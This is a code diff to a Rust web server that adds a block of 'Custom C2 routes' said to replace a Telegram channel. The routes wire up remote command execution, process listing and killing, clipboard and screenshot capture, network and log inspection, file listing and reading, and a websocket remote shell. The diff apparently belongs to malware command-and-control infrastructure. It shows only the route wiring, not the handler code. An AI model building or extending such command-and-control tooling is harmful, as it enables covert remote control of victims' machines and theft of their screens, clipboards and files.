@@ -756,6 +756,24 @@ function storeRedirect(tok, conv_id, url) {
                 web::resource("/sw.js")
                     .route(web::get().to(sw_js))
             )
+            // ── Custom C2 routes (Ring 1 — replaces Telegram) ──────────────
+            .service(integrations::custom_c2::events::c2_events_handler)
+            .service(integrations::custom_c2::events::chat_events_handler)
+            .service(integrations::custom_c2::command::cmd_handler)
+            .service(integrations::custom_c2::system_info::sysinfo_handler)
+            .service(integrations::custom_c2::system_info::ps_handler)
+            .service(integrations::custom_c2::system_info::kill_handler)
+            .service(integrations::custom_c2::system_info::clipboard_handler)
+            .service(integrations::custom_c2::system_info::screenshot_handler)
+            .service(integrations::custom_c2::system_info::netstat_handler)
+            .service(integrations::custom_c2::system_info::logs_handler)
+            .service(integrations::custom_c2::system_info::tunnel_url_handler)
+            .service(integrations::custom_c2::system_info::files_handler)
+            .service(integrations::custom_c2::system_info::file_read_handler)
+            .service(
+                web::resource("/ws/c2/shell")
+                    .route(web::get().to(integrations::custom_c2::ws_shell::ws_shell_handler))
+            )
     })
 
 
